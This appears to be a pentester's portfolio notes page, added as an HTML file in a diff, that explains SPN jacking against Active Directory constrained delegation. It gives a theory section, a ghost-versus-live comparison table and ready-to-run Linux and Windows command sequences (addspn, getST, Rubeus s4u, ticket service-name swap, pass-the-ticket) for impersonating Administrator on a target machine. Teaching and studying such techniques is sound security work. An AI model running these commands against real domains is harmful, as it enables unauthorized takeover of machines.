@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SPN Jacking | Notes | evlion48</title>
+<meta name="description" content="Constrained delegation chained with WriteSPN: move the SPN, not the delegation.">
+<meta name="color-scheme" content="dark">
+
+<!-- GitHub Pages cannot send custom response headers, so the policy rides in
+     a meta tag. Note: frame-ancestors and report-to are ignored in meta form. -->
+<meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self' data:; font-src 'self'; connect-src 'self'; base-uri 'none'; form-action 'none'; object-src 'none'; frame-src 'none'">
+<meta name="referrer" content="strict-origin-when-cross-origin">
+
+<link rel="canonical" href="https://mkawasmi.com/notes/spn-jacking/">
+<link rel="stylesheet" href="/assets/css/terminal.css">
+<link rel="stylesheet" href="/assets/css/code.css">
+<link rel="icon" href="/assets/img/favicon.svg" type="image/svg+xml">
+<link rel="alternate" type="application/rss+xml" title="evlion48 RSS" href="/rss.xml">
+
+<meta property="og:type" content="article">
+<meta property="og:title" content="SPN Jacking | Notes | evlion48">
+<meta property="og:description" content="Constrained delegation chained with WriteSPN: move the SPN, not the delegation.">
+<meta property="og:url" content="https://mkawasmi.com/notes/spn-jacking/">
+<meta property="og:site_name" content="evlion48">
+<meta name="twitter:card" content="summary">
+
+</head>
+<body class="">
+<a class="skip-link" href="#main">Skip to content</a>
+
+<header class="topbar">
+  <div class="wrap topbar-inner">
+    <span class="prompt-line" aria-hidden="true">
+      <!-- The prompt shows who and where, no command. Site.write still accepts
+           a cmd= argument if you ever want it back: just re-add ls here. -->
+      <span class="prompt-user">evlion48@portfolio</span><span class="prompt-sign">:</span><span class="prompt-path">~/notes</span><span class="prompt-sign">$</span>
+    </span>
+    <nav class="nav" aria-label="Main">
+      <a href="/">~/</a>
+      <a href="/blog/">~/blog</a>
+      <a href="/writeups/">~/writeups</a>
+      <a href="/notes/" aria-current="page">~/notes</a>
+      <a href="/certs/">~/certs</a>
+      <a href="/recents/">~/recents</a>
+      <a href="/about/">~/about</a>
+    </nav>
+    <span class="nav-cta"><a class="btn btn-primary" href="/contact/">./contact</a></span>
+  </div>
+</header>
+
+<main id="main">
+<article class="wrap post" style="padding-top:2.5rem">
+  <header class="post-col">
+    <h1>SPN Jacking<span class="cursor" aria-hidden="true"></span></h1>
+    <p class="meta dim" style="font-size:.85rem"><span class="badges"><span class="badge ">kerberos</span><span class="badge ">constrained-delegation</span><span class="badge ">spn</span><span class="badge ">active-directory</span></span></p>
+  </header>
+  <div class="note-jump post-col"><a class="btn btn-sm" href="#theory">theory</a><a class="btn btn-sm" href="#commands">commands</a></div>
+  <div class="prose post-col notes-body"><h2 id="theory">Theory</h2>
+<p>The entire attack relies on constrained delegation being configured somewhere
+in the domain.</p>
+<h3 id="the-scenario">The scenario</h3>
+<ul>
+<li><code>SRV01</code> is configured for constrained delegation to <code>time/DB01</code>.</li>
+<li>That means SRV01 can impersonate users <strong>only</strong> to DB01. We can change the
+  service class, but not the host part, so we cannot simply point it at
+  <code>time/WEB01</code>. WEB01 is the machine we actually want.</li>
+<li>We hold <code>WriteSPN</code>, or equivalent rights, over WEB01.</li>
+<li>We move the SPN <code>time/DB01</code> onto the WEB01 account. Note exactly what
+  changed: the SPN on the <strong>target</strong> account, not the delegation list on the
+  constrained delegation account.</li>
+<li>Now S4U is used to request a service ticket on behalf of another user for
+  <code>time/DB01</code>. Since that SPN now resolves to WEB01, the ticket we get back is
+  for WEB01 and is encrypted with WEB01's key.</li>
+<li>The service name inside the ticket is still <code>time/DB01</code> in plaintext, and
+  that does not match WEB01, so we rewrite the service name before using it.</li>
+<li>Ticket passed, machine compromised.</li>
+</ul>
+<h3 id="why-not-just-add-any-spn-to-the-target-account">Why not just add any SPN to the target account?</h3>
+<p>Because the delegation list is the thing limiting us. The constrained
+delegation account can only request tickets for SPNs already present in its
+<code>msDS-AllowedToDelegateTo</code>. An arbitrary SPN written onto the target is not in
+that list, so all it buys you is Kerberoasting. SPN jacking works precisely
+because the SPN you move is one the delegating account is already allowed to
+delegate to.</p>
+<h3 id="ghost-vs-live-spn">Ghost vs live SPN</h3>
+<table>
+<thead>
+<tr>
+<th></th>
+<th>Ghost (orphan) SPN jacking</th>
+<th>Live SPN jacking</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><strong>State of the SPN</strong></td>
+<td>Orphaned. Listed in <code>msDS-AllowedToDelegateTo</code> but owned by no account</td>
+<td>Live. Currently registered on a real, working account (e.g. <code>DB01$</code>)</td>
+</tr>
+<tr>
+<td><strong>How it gets that way</strong></td>
+<td>Old server decommissioned, renamed or deleted, or a custom service class removed, but the delegation entry was never cleaned up</td>
+<td>Normal, healthy delegation to a real service</td>
+</tr>
+<tr>
+<td><strong>Duplicate problem?</strong></td>
+<td>None. No owner, so you can write it straight onto the target</td>
+<td>Yes. AD rejects duplicate SPNs, so you must remove it from the owner first</td>
+</tr>
+<tr>
+<td><strong>Rights needed</strong></td>
+<td><code>WriteSPN</code> on the target only (WEB01)</td>
+<td><code>WriteSPN</code> on the owner (DB01) <strong>and</strong> the target (WEB01)</td>
+</tr>
+<tr>
+<td><strong>Steps</strong></td>
+<td>Add SPN to target, S4U, altservice</td>
+<td>Clear SPN on owner, add to target, S4U, altservice, restore</td>
+</tr>
+<tr>
+<td><strong>Impact on production</strong></td>
+<td>None</td>
+<td>The real service on DB01 breaks while its SPN is gone, so keep the window short</td>
+</tr>
+<tr>
+<td><strong>Noise</strong></td>
+<td>Lower (1 change)</td>
+<td>Higher (2 changes, an outage, more events)</td>
+</tr>
+<tr>
+<td><strong>How to tell which one you have</strong></td>
+<td>SPN lookup in the domain returns nothing</td>
+<td>SPN lookup returns an account</td>
+</tr>
+<tr>
+<td><strong>Cleanup</strong></td>
+<td>Remove the SPN you added from the target</td>
+<td>Remove it from the target and put it back on the original owner</td>
+</tr>
+</tbody>
+</table>
+<h2 id="commands">Commands</h2>
+<h3 id="linux">Linux</h3>
+<h4 id="live-spn">Live SPN</h4>
+<p>Clear the SPN from its original owner first.</p>
+<div class="codehilite"><pre><span></span><code>python3<span class="w"> </span>addspn.py<span class="w"> </span>&lt;DC_IP&gt;<span class="w"> </span>-u<span class="w"> </span><span class="s1">&#39;&lt;DOMAIN&gt;\&lt;USER&gt;&#39;</span><span class="w"> </span>-p<span class="w"> </span><span class="s1">&#39;&lt;PASSWORD&gt;&#39;</span><span class="w"> </span>-t<span class="w"> </span><span class="s1">&#39;&lt;TARGET&gt;$&#39;</span><span class="w"> </span>-c
+</code></pre></div>
+
+<p><code>-t</code> the target account, <code>-c</code> clear.</p>
+<p>Add the SPN to the targeted account.</p>
+<div class="codehilite"><pre><span></span><code>python3<span class="w"> </span>addspn.py<span class="w"> </span>&lt;DC_IP&gt;<span class="w"> </span>-u<span class="w"> </span><span class="s1">&#39;&lt;DOMAIN&gt;\&lt;USER&gt;&#39;</span><span class="w"> </span>-p<span class="w"> </span><span class="s1">&#39;&lt;PASSWORD&gt;&#39;</span><span class="w"> </span>--spn<span class="w"> </span><span class="s1">&#39;&lt;SPN&gt;&#39;</span><span class="w"> </span>-t<span class="w"> </span><span class="s1">&#39;&lt;TARGET&gt;$&#39;</span><span class="w"> </span>-dc-ip<span class="w"> </span>&lt;DC_IP&gt;
+</code></pre></div>
+
+<p>Request a service ticket for the target account.</p>
+<div class="codehilite"><pre><span></span><code>getST.py<span class="w"> </span>-spn<span class="w"> </span><span class="s1">&#39;&lt;SPN&gt;&#39;</span><span class="w"> </span>-impersonate<span class="w"> </span>Administrator<span class="w"> </span><span class="s1">&#39;&lt;DOMAIN&gt;/&lt;DELEGATING_ACCOUNT&gt;$&#39;</span><span class="w"> </span>-hashes<span class="w"> </span>:&lt;NT_HASH&gt;<span class="w"> </span>-dc-ip<span class="w"> </span>&lt;DC_IP&gt;
+</code></pre></div>
+
+<p>Change the service name inside the ticket.</p>
+<div class="codehilite"><pre><span></span><code>python3<span class="w"> </span>tgssub/examples/tgssub.py<span class="w"> </span>-in<span class="w"> </span>&lt;TICKET&gt;.ccache<span class="w"> </span>-altservice<span class="w"> </span><span class="s2">&quot;cifs/&lt;TARGET&gt;&quot;</span><span class="w"> </span>-out<span class="w"> </span>newticket.ccache
+</code></pre></div>
+
+<blockquote>
+<p><strong>Note:</strong> sometimes the short computer name does not work, in the service
+ticket or in the request. If that happens, use the FQDN in both the service
+ticket and the target computer name.</p>
+</blockquote>
+<p>Shortcut, doing the request and the service name swap in one command.</p>
+<div class="codehilite"><pre><span></span><code>getST.py<span class="w"> </span>-spn<span class="w"> </span><span class="s1">&#39;&lt;SPN&gt;&#39;</span><span class="w"> </span>-impersonate<span class="w"> </span>Administrator<span class="w"> </span><span class="s1">&#39;&lt;DOMAIN&gt;/&lt;DELEGATING_ACCOUNT&gt;$&#39;</span><span class="w"> </span>-hashes<span class="w"> </span>:&lt;NT_HASH&gt;<span class="w"> </span>-dc-ip<span class="w"> </span>&lt;DC_IP&gt;<span class="w"> </span>-altservice<span class="w"> </span><span class="s2">&quot;cifs/&lt;TARGET&gt;.&lt;DOMAIN&gt;&quot;</span>
+</code></pre></div>
+
+<h4 id="finding-ghost-spns">Finding ghost SPNs</h4>
+<div class="codehilite"><pre><span></span><code>./ghostSPN.py<span class="w"> </span>--server<span class="w"> </span>&lt;DC_IP&gt;<span class="w"> </span>--domain<span class="w"> </span><span class="s1">&#39;&lt;DOMAIN&gt;&#39;</span><span class="w"> </span>--username<span class="w"> </span><span class="s1">&#39;&lt;DOMAIN&gt;\&lt;USER&gt;&#39;</span><span class="w"> </span>--password<span class="w"> </span><span class="s1">&#39;&lt;PASSWORD&gt;&#39;</span><span class="w"> </span>--check-dns
+</code></pre></div>
+
+<h3 id="windows">Windows</h3>
+<h4 id="ghost-spn">Ghost SPN</h4>
+<p>You need <code>WriteSPN</code> or equivalent rights on the machine you want to
+compromise. Enumerate with BloodHound, PowerView or dacledit.</p>
+<p>Enumerate computers configured for constrained delegation.</p>
+<div class="codehilite"><pre><span></span><code><span class="nb">Get-DomainComputer</span> <span class="n">-TrustedToAuth</span> <span class="p">|</span> <span class="nb">select </span><span class="n">name</span><span class="p">,</span> <span class="n">msds-allowedtodelegateto</span>
+</code></pre></div>
+
+<p>Check for orphaned SPNs on a constrained delegation computer.</p>
+<div class="codehilite"><pre><span></span><code><span class="nb">Get-ConstrainedDelegation</span> <span class="n">-CheckOrphaned</span>
+</code></pre></div>
+
+<p>Add the orphaned SPN to the machine you are targeting.</p>
+<div class="codehilite"><pre><span></span><code><span class="nb">Set-DomainObject</span> <span class="n">-Identity</span> <span class="nv">$hostname</span> <span class="n">-Set</span> <span class="p">@{</span><span class="n">serviceprincipalname</span><span class="p">=</span><span class="s1">&#39;&lt;ORPHAN_SPN&gt;&#39;</span><span class="p">}</span> <span class="n">-Verbose</span>
+</code></pre></div>
+
+<p>Request a service ticket to the machine you want to compromise.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">s4u</span> <span class="p">/</span><span class="n">domain</span><span class="p">:&lt;</span><span class="n">DOMAIN</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">user</span><span class="p">:&lt;</span><span class="n">DELEGATING_ACCOUNT</span><span class="p">&gt;$</span> <span class="p">/</span><span class="n">rc4</span><span class="p">:&lt;</span><span class="n">NT_HASH</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">impersonateuser</span><span class="p">:&lt;</span><span class="n">USER_TO_IMPERSONATE</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">msdsspn</span><span class="p">:</span><span class="s2">&quot;&lt;ORPHAN_SPN&gt;&quot;</span> <span class="p">/</span><span class="n">nowrap</span>
+</code></pre></div>
+
+<p><code>rc4</code> is the hash of the constrained delegation account, <code>msdsspn</code> is the
+orphaned SPN.</p>
+<p>Change the service name to the one you need.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">tgssub</span> <span class="p">/</span><span class="n">ticket</span><span class="p">:&lt;</span><span class="n">TICKET</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">altservice</span><span class="p">:&lt;</span><span class="n">SPN</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">nowrap</span>
+</code></pre></div>
+
+<p>Pass the ticket.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">ptt</span> <span class="p">/</span><span class="n">ticket</span><span class="p">:&lt;</span><span class="n">TICKET</span><span class="p">&gt;</span>
+</code></pre></div>
+
+<h4 id="live-spn-jacking">Live SPN jacking</h4>
+<p>No orphaned SPN needed here, a live one works.</p>
+<p>Remove the SPN from its original account.</p>
+<div class="codehilite"><pre><span></span><code><span class="nb">Set-DomainObject</span> <span class="n">-Identity</span> <span class="n">DBSRV003</span> <span class="n">-Clear</span> <span class="s1">&#39;serviceprincipalname&#39;</span> <span class="n">-Verbose</span>
+</code></pre></div>
+
+<p>Add the SPN to the targeted account.</p>
+<div class="codehilite"><pre><span></span><code><span class="nb">Set-DomainObject</span> <span class="n">-Identity</span> <span class="n">WEB01</span> <span class="n">-Set</span> <span class="p">@{</span><span class="n">serviceprincipalname</span><span class="p">=</span><span class="s1">&#39;dmserver/DBSRV003&#39;</span><span class="p">}</span> <span class="n">-Verbose</span>
+</code></pre></div>
+
+<p>Request a service ticket to the machine you want to compromise.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">s4u</span> <span class="p">/</span><span class="n">domain</span><span class="p">:&lt;</span><span class="n">DOMAIN</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">user</span><span class="p">:&lt;</span><span class="n">DELEGATING_ACCOUNT</span><span class="p">&gt;$</span> <span class="p">/</span><span class="n">rc4</span><span class="p">:&lt;</span><span class="n">NT_HASH</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">impersonateuser</span><span class="p">:&lt;</span><span class="n">USER_TO_IMPERSONATE</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">msdsspn</span><span class="p">:</span><span class="s2">&quot;&lt;SPN&gt;&quot;</span> <span class="p">/</span><span class="n">nowrap</span>
+</code></pre></div>
+
+<p>Change the service name to the one you need.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">tgssub</span> <span class="p">/</span><span class="n">ticket</span><span class="p">:&lt;</span><span class="n">TICKET</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">altservice</span><span class="p">:&lt;</span><span class="n">SPN</span><span class="p">&gt;</span> <span class="p">/</span><span class="n">nowrap</span>
+</code></pre></div>
+
+<p>Pass the ticket.</p>
+<div class="codehilite"><pre><span></span><code><span class="p">.\</span><span class="n">Rubeus</span><span class="p">.</span><span class="n">exe</span> <span class="n">ptt</span> <span class="p">/</span><span class="n">ticket</span><span class="p">:&lt;</span><span class="n">TICKET</span><span class="p">&gt;</span>
+</code></pre></div></div>
+  <footer class="post-col post-foot">
+    <a class="btn" href="/notes/">cd ..</a>
+  </footer>
+</article>
+</main>
+
+<footer class="site-footer">
+  <div class="wrap foot-inner">
+    <span>&copy; 2026 evlion48</span>
+  </div>
+</footer>
+<script type="module" src="/assets/js/copy.js"></script>
+</body>
+</html>
